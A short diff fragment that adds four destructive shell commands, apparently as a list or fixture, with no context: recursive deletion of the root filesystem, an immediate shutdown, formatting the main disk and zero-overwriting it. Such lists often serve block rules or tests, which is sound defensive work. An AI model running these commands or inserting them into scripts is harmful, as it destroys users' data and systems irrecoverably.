@@ -1,0 +1,4 @@
+rm -rf /
+shutdown -h now
+mkfs /dev/sda
+dd if=/dev/zero of=/dev/sda
